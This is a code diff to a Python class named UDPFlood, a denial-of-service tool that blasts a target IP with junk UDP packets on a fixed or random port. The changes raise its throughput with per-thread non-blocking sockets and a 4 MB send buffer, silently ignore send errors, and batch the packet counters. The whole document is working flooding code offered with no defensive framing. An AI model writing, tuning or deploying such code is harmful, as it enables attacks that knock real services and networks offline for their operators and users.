@@ -38,9 +38,13 @@ class UDPFlood:
         self.sent    = 0
         self.total   = 0
         self.start   = 0
+        self.data    = b"x" * self.force
 
-        self.client = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        self.data   = b"x" * self.force
+    def _make_socket(self):
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 4 * 1024 * 1024)
+        s.setblocking(False)
+        return s
 
     def flood(self, duration=None):
         self.on    = True
@@ -56,14 +60,29 @@ class UDPFlood:
         self.stop()
 
     def _send(self):
+        s    = self._make_socket()
+        data = self.data
+        ip   = self.ip
+        port = self.port
+        local_sent = 0
+        i = 0
         while self.on:
             try:
-                port = self.port or randint(1, 65535)
-                self.client.sendto(self.data, (self.ip, port))
-                with self._lock:
-                    self.sent += len(self.data)
+                p = port or randint(1, 65535)
+                s.sendto(data, (ip, p))
+                local_sent += len(data)
+            except BlockingIOError:
+                pass
             except Exception:
                 pass
+            i += 1
+            if i >= 1000:
+                with self._lock:
+                    self.sent += local_sent
+                local_sent = 0
+                i = 0
+        with self._lock:
+            self.sent += local_sent
 
     def _info(self, duration=None):
         interval = 1.0
